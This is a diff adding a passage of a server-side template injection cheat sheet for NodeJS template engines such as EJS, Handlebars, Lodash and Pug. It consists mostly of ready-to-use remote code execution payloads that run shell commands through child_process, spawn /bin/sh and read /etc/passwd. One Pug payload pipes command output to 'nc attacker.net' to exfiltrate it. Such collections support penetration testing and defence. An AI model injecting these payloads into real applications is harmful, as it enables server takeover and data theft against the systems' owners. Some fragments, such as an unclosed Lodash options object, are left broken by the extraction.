@@ -1,0 +1,59 @@
+Generic code injection payloads work for many NodeJS-based template engines, such as DotJS, EJS, PugJS, UnderscoreJS and Eta.
+// Rendered RCE
+global.process.mainModule.require("child_process").execSync("id").toString()
+// Error-Based RCE
+global.process.mainModule.require("Y:/A:/"+global.process.mainModule.require("child_process").execSync("id").toString())
+""["x"][global.process.mainModule.require("child_process").execSync("id").toString()]
+// Boolean-Based RCE
+[""][0 + !(global.process.mainModule.require("child_process").spawnSync("id", options={shell:true}).status===0)]["length"]
+// Time-Based RCE
+global.process.mainModule.require("child_process").execSync("id && sleep 5").toString()
+NunjucksJS is also capable of executing these payloads using `{{range.constructor(' ... ')()}}`.
+[Official website](https://handlebarsjs.com/)
+{{this}}
+This payload only work in handlebars versions, fixed in [GHSA-q42p-pg8m-cqh6](https://github.com/advisories/GHSA-q42p-pg8m-cqh6):
+- `>= 4.1.0`, `< 4.1.2`
+- `>= 4.0.0`, `< 4.0.14`
+- `< 3.0.7`
+{{#with "s" as |string|}}
+  {{#with "e"}}
+    {{#with split as |conslist|}}
+      {{this.pop}}
+      {{this.push (lookup string.sub "constructor")}}
+      {{#with string.split as |codelist|}}
+        {{this.pop}}
+        {{this.push "return require('child_process').execSync('ls -la');"}}
+        {{#each conslist}}
+          {{#with (string.sub.apply 0 codelist)}}
+            {{this}}
+          {{/with}}
+        {{/each}}
+      {{/with}}
+    {{/with}}
+  {{/with}}
+{{/with}}
+[Official website](https://lodash.com/docs/4.17.15)
+How to create a template:
+const _ = require('lodash');
+string = "{{= username}}"
+const options = {
+  evaluate: /\{\{(.+?)\}\}/g,
+  interpolate: /\{\{=(.+?)\}\}/g,
+  escape: /\{\{-(.+?)\}\}/g,
+_.template(string, options);
+- **string:** The template string.
+- **options.interpolate:** It is a regular expression that specifies the HTML *interpolate* delimiter.
+- **options.evaluate:** It is a regular expression that specifies the HTML *evaluate* delimiter.
+- **options.escape:** It is a regular expression that specifies the HTML *escape* delimiter.
+For the purpose of RCE, the delimiter of templates is determined by the **options.evaluate** parameter.
+{{= _.VERSION}}
+${= _.VERSION}
+<%= _.VERSION %>
+{{= _.templateSettings.evaluate }}
+{{x=Object}}{{w=a=new x}}{{w.type="pipe"}}{{w.readable=1}}{{w.writable=1}}{{a.file="/bin/sh"}}{{a.args=["/bin/sh","-c","id;ls"]}}{{a.stdio=[w,w]}}{{process.binding("spawn_sync").spawn(a).output}}
+[Official website](https://pugjs.org/api/getting-started.html)
+- var x = root.process
+- x = x.mainModule.require
+- x = x('child_process')
+= x.exec('id | nc attacker.net 80')
+#{root.process.mainModule.require('child_process').spawnSync('cat', ['/etc/passwd']).stdout}
